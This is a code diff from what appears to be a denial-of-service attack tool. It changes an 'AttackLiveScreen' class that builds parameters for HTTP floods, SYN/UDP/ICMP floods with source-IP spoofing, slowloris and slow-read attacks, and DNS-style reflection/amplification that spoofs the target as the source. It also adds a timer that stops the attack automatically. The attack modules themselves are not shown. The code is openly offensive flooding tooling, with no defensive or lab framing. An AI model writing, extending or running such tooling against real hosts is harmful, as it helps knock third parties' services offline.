@@ -146,21 +146,48 @@ class AttackLiveScreen(Screen):
         self._session = session
         module = module_cls(session=session, event_bus=None)
 
+        duration = float(self.config.get("duration", 0) or 0)
+
         async def run_attack():
-            kwargs = {
-                "target": self.config.get("target", "localhost"),
-                "port": self.config.get("port", 443),
-                "rate": self.config.get("rate", 1000),
-                "concurrent": self.config.get("concurrent", 100),
-                **(
-                    {"method": self.config.get("method", "GET")}
-                    if self.config["attack_type"] in ("http_flood", "layer7")
-                    else {}
-                ),
-            }
+            attack = self.config["attack_type"]
+            kwargs: dict = {"target": self.config.get("target", "localhost")}
+            kwargs["rate"] = self.config.get("rate", 1000)
+            kwargs["duration"] = duration
+            if attack in ("http_flood", "layer7"):
+                kwargs.update(
+                    concurrent=self.config.get("concurrent", 100),
+                    method=self.config.get("method", "GET"),
+                    path=self.config.get("path", "/"),
+                    workers=self.config.get("workers", 4),
+                    http2=self.config.get("http2", False),
+                )
+            elif attack in ("syn_flood", "udp_flood", "icmp_flood"):
+                kwargs.update(
+                    port=self.config.get("port", 443),
+                    spoof=self.config.get("spoof", False),
+                    threads=self.config.get("workers", 10),
+                )
+                if attack == "udp_flood":
+                    kwargs["packet_size"] = 512
+            elif attack == "slowloris":
+                kwargs.update(connections=self.config.get("concurrent", 100), timeout=120)
+            elif attack == "slow_read":
+                kwargs.update(connections=self.config.get("concurrent", 20), read_delay=1.0)
+            elif attack == "amplification":
+                kwargs.update(
+                    reflector_ip=self.config.get("reflector", ""),
+                    service=self.config.get("service", "dns"),
+                    spoof_src=self.config.get("target", ""),
+                )
             await module.start(**kwargs)
 
-        self._task = asyncio.create_task(run_attack())
+        if duration > 0:
+            asyncio.create_task(self._auto_stop(duration))
+        self._task: asyncio.Task | None = asyncio.create_task(run_attack())
+
+    async def _auto_stop(self, duration: float) -> None:
+        await asyncio.sleep(duration)
+        self._session.stop()
 
     def _setup_log_file(self) -> None:
         target = self.config.get("target", "unknown")
